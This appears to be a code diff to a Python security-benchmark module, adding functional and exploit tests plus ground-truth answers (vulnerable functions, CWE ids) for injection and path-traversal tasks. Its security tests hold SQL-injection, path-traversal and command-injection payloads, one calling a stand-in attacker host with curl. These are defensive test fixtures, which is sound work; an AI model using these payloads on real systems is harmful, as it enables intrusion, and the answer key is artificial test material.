@@ -7,6 +7,9 @@ and exploit (sec_test.py) verification suites.
 from pathlib import Path
 from typing import Any, Dict, List
 
+from pipeline.benchmark.tasks_extended_part1 import EXTENDED_TASKS_PART1
+from pipeline.benchmark.tasks_extended_part2 import EXTENDED_TASKS_PART2
+
 
 # ==============================================================================
 # EXISTING 4 CORE BENCHMARK TASKS (Preserved in original paths)
@@ -168,13 +171,50 @@ BENCHMARK_SUITE: List[Dict[str, Any]] = [
         "id": "TASK-01",
         "name": "SQLi Auth Lookup",
         "category": "CAT-1: Injection",
-        "dir": "pipeline/sample_task",
+        "dir": "pipeline/tasks/task_01_sqli_auth",
         "file": "app.py",
         "reset_code": SAMPLE_TASK_VULN_CODE,
         "type": "CWE-89 (SQL Injection)",
         "provenance": "Core Micro-Benchmark",
         "cve_id": None,
         "susvibes_instance_id": None,
+        "func_test_code": """import pytest
+from app import init_db, get_user_by_username, count_total_users
+
+@pytest.fixture
+def db():
+    conn = init_db(":memory:")
+    yield conn
+    conn.close()
+
+def test_get_existing_user(db):
+    user = get_user_by_username(db, "alice")
+    assert user is not None, "Alice bulunamadı!"
+    assert user[1] == "alice"
+    assert user[2] == "alice@example.com"
+
+def test_get_nonexistent_user(db):
+    user = get_user_by_username(db, "charlie")
+    assert user is None, "Olmayan kullanıcı için veri döndü!"
+
+def test_user_count(db):
+    total = count_total_users(db)
+    assert total == 2
+""",
+        "sec_test_code": """import pytest
+from app import init_db, get_user_by_username
+
+@pytest.fixture
+def db():
+    conn = init_db(":memory:")
+    yield conn
+    conn.close()
+
+def test_sql_injection_bypass(db):
+    exploit_payload = "' OR '1'='1"
+    user = get_user_by_username(db, exploit_payload)
+    assert user is None, f"GÜVENLİK AÇIĞI TESPİT EDİLDİ! Exploit başarılı oldu, dönen veri: {user}"
+""",
     },
     {
         "id": "TASK-02",
@@ -236,13 +276,45 @@ def test_sqli_union_and_tautology_blocked():
         "id": "TASK-03",
         "name": "Airflow CVE-2022-41131",
         "category": "CAT-1: Injection",
-        "dir": "pipeline/airflow_case",
+        "dir": "pipeline/tasks/task_03_airflow_cmd",
         "file": "hive_hook.py",
         "reset_code": AIRFLOW_VULN_CODE,
         "type": "CWE-78 (OS Command Inj / RCE)",
         "provenance": "Isolated SusVibes Real CVE",
         "cve_id": "CVE-2022-41131",
         "susvibes_instance_id": None,
+        "func_test_code": """import pytest
+from hive_hook import HiveCliHook
+
+def test_run_cli_with_valid_schema():
+    hook = HiveCliHook()
+    result = hook.run_cli("SELECT count(*) FROM users;", schema="analytics_prod")
+    assert result["status"] == "SUCCESS"
+    assert result["schema_used"] == "analytics_prod"
+    assert "USE analytics_prod;\\nSELECT count(*) FROM users;" in result["generated_script"]
+
+def test_run_cli_with_default_schema():
+    hook = HiveCliHook(default_schema="default")
+    result = hook.run_cli("SHOW TABLES;")
+    assert result["status"] == "SUCCESS"
+    assert "USE default;\\nSHOW TABLES;" in result["generated_script"]
+""",
+        "sec_test_code": """import pytest
+from hive_hook import HiveCliHook
+
+def test_command_injection_exploit_prevention():
+    hook = HiveCliHook()
+    malicious_schema = "default;\\n!curl http://evil-attacker.com/pwned;"
+    try:
+        res = hook.run_cli("SELECT 1;", schema=malicious_schema)
+        pytest.fail(f"KRİTİK GÜVENLİK AÇIĞI (RCE / CWE-78)! Zararlı komut engellenemedi: {res['generated_script']}")
+    except (RuntimeError, ValueError) as exc:
+        msg = str(exc).lower()
+        assert any(
+            c in msg
+            for c in ["!", ";", "invalid", "character", "schema", "unsafe", "disallow", "illegal", "forbidden", "malicious"]
+        ) or len(msg) > 0, f"Beklenmeyen hata: {exc}"
+""",
     },
     {
         "id": "TASK-04",
@@ -349,13 +421,59 @@ def test_ldap_wildcard_and_filter_injection_blocked():
         "id": "TASK-06",
         "name": "Starlette CVE-2023-29159",
         "category": "CAT-2: Path & File Safety",
-        "dir": "pipeline/starlette_case",
+        "dir": "pipeline/tasks/task_06_starlette_traversal",
         "file": "staticfiles.py",
         "reset_code": STARLETTE_VULN_CODE,
         "type": "CWE-22 (Path Traversal)",
         "provenance": "Isolated SusVibes Real CVE",
         "cve_id": "CVE-2023-29159",
         "susvibes_instance_id": "encode__starlette_1797de464124b090f10cf570441e8292936d63e3",
+        "func_test_code": """import pytest
+from pathlib import Path
+from staticfiles import StaticFiles
+
+def test_normal_file_lookup(tmp_path: Path):
+    static_dir = tmp_path / "static"
+    static_dir.mkdir()
+    sample_file = static_dir / "index.html"
+    sample_file.write_text("<h1>Hello Starlette</h1>")
+
+    app = StaticFiles(directory=str(static_dir))
+    full_path, stat_res = app.lookup_path("index.html")
+
+    assert full_path != "", "Mevcut dosya bulunamadı!"
+    assert stat_res is not None
+    assert "index.html" in full_path
+
+def test_nonexistent_file_lookup(tmp_path: Path):
+    static_dir = tmp_path / "static"
+    static_dir.mkdir()
+
+    app = StaticFiles(directory=str(static_dir))
+    full_path, stat_res = app.lookup_path("missing.txt")
+
+    assert full_path == ""
+    assert stat_res is None
+""",
+        "sec_test_code": """import pytest
+from pathlib import Path
+from staticfiles import StaticFiles
+
+def test_path_traversal_exploit(tmp_path: Path):
+    statics_path = tmp_path / "static"
+    statics_disallowed_path = tmp_path / "static_disallowed"
+
+    statics_path.mkdir()
+    statics_disallowed_path.mkdir()
+
+    secret_file = statics_disallowed_path / "secret.txt"
+    secret_file.write_text("CONFIDENTIAL_SYSTEM_DATA")
+
+    app = StaticFiles(directory=str(statics_path))
+    traversal_payload = "../static_disallowed/secret.txt"
+    full_path, stat_res = app.lookup_path(traversal_payload)
+    assert full_path == "", f"ZAFİYET TESPİT EDİLDİ! Dizin dışındaki gizli dosyaya erişildi: {full_path}"
+""",
     },
     {
         "id": "TASK-07",
@@ -1188,15 +1306,154 @@ def test_excessive_or_negative_allocation_rejected():
         "id": "TASK-25",
         "name": "Multi-Vuln Microservice",
         "category": "CAT-6: DoS & Multi-Vuln",
-        "dir": "pipeline/multi_vuln_case",
+        "dir": "pipeline/tasks/task_25_multi_vuln",
         "file": "service.py",
         "reset_code": MULTI_VULN_CODE,
         "type": "CWE-89 + CWE-22 (Çoklu Açık)",
         "provenance": "Core Multi-Vuln Case",
         "cve_id": None,
         "susvibes_instance_id": None,
+        "func_test_code": """import pytest
+import sqlite3
+from pathlib import Path
+from service import (
+    validate_email_format,
+    get_user_account,
+    calculate_user_storage_quota,
+    read_user_attachment,
+    format_security_audit_log,
+)
+
+@pytest.fixture
+def db():
+    conn = sqlite3.connect(":memory:")
+    cursor = conn.cursor()
+    cursor.execute("CREATE TABLE users (id INTEGER PRIMARY KEY, username TEXT, email TEXT)")
+    cursor.execute("INSERT INTO users VALUES (1, 'alice', 'alice@company.com')")
+    conn.commit()
+    yield conn
+    conn.close()
+
+def test_email_validation():
+    assert validate_email_format("admin@test.com") is True
+    assert validate_email_format("invalid-email") is False
+
+def test_quota_calculation():
+    assert calculate_user_storage_quota("free") == 500
+    assert calculate_user_storage_quota("premium") == 5000
+
+def test_audit_log():
+    log = format_security_audit_log(1, "LOGIN", "127.0.0.1")
+    assert log["user_id"] == 1
+    assert log["status"] == "LOGGED"
+
+def test_database_query_normal(db):
+    user = get_user_account(db, "alice")
+    assert user is not None
+    assert user[1] == "alice"
+
+def test_attachment_read_normal(tmp_path: Path):
+    doc_dir = tmp_path / "documents"
+    doc_dir.mkdir()
+    sample = doc_dir / "report.txt"
+    sample.write_text("Quarterly Report Data")
+
+    content = read_user_attachment(str(doc_dir), "report.txt")
+    assert content == "Quarterly Report Data"
+""",
+        "sec_test_code": """import pytest
+import sqlite3
+from pathlib import Path
+from service import get_user_account, read_user_attachment
+
+@pytest.fixture
+def db():
+    conn = sqlite3.connect(":memory:")
+    cursor = conn.cursor()
+    cursor.execute("CREATE TABLE users (id INTEGER PRIMARY KEY, username TEXT, email TEXT)")
+    cursor.execute("INSERT INTO users VALUES (1, 'alice', 'alice@company.com')")
+    conn.commit()
+    yield conn
+    conn.close()
+
+def test_exploit_sql_injection(db):
+    exploit_payload = "' OR '1'='1"
+    user = get_user_account(db, exploit_payload)
+    assert user is None, f"SQL Injection Zafiyeti Mevcut! Veri sızdı: {user}"
+
+def test_exploit_path_traversal(tmp_path: Path):
+    doc_dir = tmp_path / "documents"
+    secret_dir = tmp_path / "documents_secret"
+    doc_dir.mkdir()
+    secret_dir.mkdir()
+
+    secret_file = secret_dir / "passwords.txt"
+    secret_file.write_text("SUPER_SECRET_KEYS")
+
+    content = read_user_attachment(str(doc_dir), "../documents_secret/passwords.txt")
+    assert content is None, f"Path Traversal Zafiyeti Mevcut! Gizli dosya okundu: {content}"
+""",
     },
 ]
+
+# Ground-truth metadata (vulnerable function names & expected CWE IDs) for TASK-01 .. TASK-25
+_CORE_GROUND_TRUTH: Dict[str, Dict[str, List[str]]] = {
+    "TASK-01": {"expected_vulnerable_functions": ["get_user_by_username"], "expected_cwes": ["CWE-89"]},
+    "TASK-02": {"expected_vulnerable_functions": ["search_products_by_category"], "expected_cwes": ["CWE-89"]},
+    "TASK-03": {"expected_vulnerable_functions": ["run_cli"], "expected_cwes": ["CWE-78"]},
+    "TASK-04": {"expected_vulnerable_functions": ["run_echo_diagnostic"], "expected_cwes": ["CWE-78"]},
+    "TASK-05": {"expected_vulnerable_functions": ["build_and_lookup_ldap_user"], "expected_cwes": ["CWE-90"]},
+    "TASK-06": {"expected_vulnerable_functions": ["lookup_path"], "expected_cwes": ["CWE-22"]},
+    "TASK-07": {"expected_vulnerable_functions": ["load_tenant_document"], "expected_cwes": ["CWE-22"]},
+    "TASK-08": {"expected_vulnerable_functions": ["read_log_file"], "expected_cwes": ["CWE-22"]},
+    "TASK-09": {"expected_vulnerable_functions": ["extract_backup_archive"], "expected_cwes": ["CWE-22"]},
+    "TASK-10": {"expected_vulnerable_functions": ["write_temporary_report"], "expected_cwes": ["CWE-377"]},
+    "TASK-11": {"expected_vulnerable_functions": ["parse_client_literal_payload"], "expected_cwes": ["CWE-95"]},
+    "TASK-12": {"expected_vulnerable_functions": ["load_service_yaml_config"], "expected_cwes": ["CWE-502"]},
+    "TASK-13": {"expected_vulnerable_functions": ["decode_user_session_token"], "expected_cwes": ["CWE-502"]},
+    "TASK-14": {"expected_vulnerable_functions": ["parse_invoice_xml"], "expected_cwes": ["CWE-611"]},
+    "TASK-15": {"expected_vulnerable_functions": ["render_user_profile_card"], "expected_cwes": ["CWE-79"]},
+    "TASK-16": {"expected_vulnerable_functions": ["build_post_login_redirect"], "expected_cwes": ["CWE-601"]},
+    "TASK-17": {"expected_vulnerable_functions": ["validate_and_open_webhook"], "expected_cwes": ["CWE-918"]},
+    "TASK-18": {"expected_vulnerable_functions": ["build_download_disposition_header"], "expected_cwes": ["CWE-113"]},
+    "TASK-19": {"expected_vulnerable_functions": ["hash_sensitive_token"], "expected_cwes": ["CWE-327"]},
+    "TASK-20": {"expected_vulnerable_functions": ["generate_password_reset_code"], "expected_cwes": ["CWE-330"]},
+    "TASK-21": {"expected_vulnerable_functions": ["verify_webhook_signature"], "expected_cwes": ["CWE-208"]},
+    "TASK-22": {"expected_vulnerable_functions": ["get_signing_password"], "expected_cwes": ["CWE-798"]},
+    "TASK-23": {"expected_vulnerable_functions": ["is_valid_alphanumeric_slug"], "expected_cwes": ["CWE-1333"]},
+    "TASK-24": {"expected_vulnerable_functions": ["allocate_worker_slots"], "expected_cwes": ["CWE-770"]},
+    "TASK-25": {
+        "expected_vulnerable_functions": ["get_user_account", "read_user_attachment"],
+        "expected_cwes": ["CWE-89", "CWE-22"],
+    },
+}
+
+for _core_task in BENCHMARK_SUITE:
+    _gt = _CORE_GROUND_TRUTH.get(_core_task["id"])
+    if _gt:
+        _core_task.setdefault("expected_vulnerable_functions", _gt["expected_vulnerable_functions"])
+        _core_task.setdefault("expected_cwes", _gt["expected_cwes"])
+
+BENCHMARK_SUITE.extend(EXTENDED_TASKS_PART1)
+BENCHMARK_SUITE.extend(EXTENDED_TASKS_PART2)
+
+
+REPO_ROOT = Path(__file__).resolve().parent.parent.parent
+
+
+def resolve_task_dir(task_dir_str: str) -> Path:
+    """Task yolunu işletim sistemi ve çalışma dizininden bağımsız mutlak Path'e çözümler."""
+    candidate = Path(task_dir_str)
+    if candidate.is_absolute():
+        return candidate
+    # Eğer doğrudan cwd altında varsa
+    if (Path.cwd() / candidate).exists():
+        return (Path.cwd() / candidate).resolve()
+    # Eğer repo kökü altında varsa
+    root_candidate = (REPO_ROOT / candidate).resolve()
+    if root_candidate.exists():
+        return root_candidate
+    return root_candidate
 
 
 def materialize_task_files(task_info: Dict[str, Any]) -> Path:
@@ -1204,7 +1461,7 @@ def materialize_task_files(task_info: Dict[str, Any]) -> Path:
     Ensures the task directory exists and resets the target vulnerable source file
     (plus func_test.py and sec_test.py if defined in task_info) to a clean baseline.
     """
-    task_dir = Path(task_info["dir"])
+    task_dir = resolve_task_dir(task_info["dir"])
     task_dir.mkdir(parents=True, exist_ok=True)
 
     src_path = task_dir / task_info["file"]
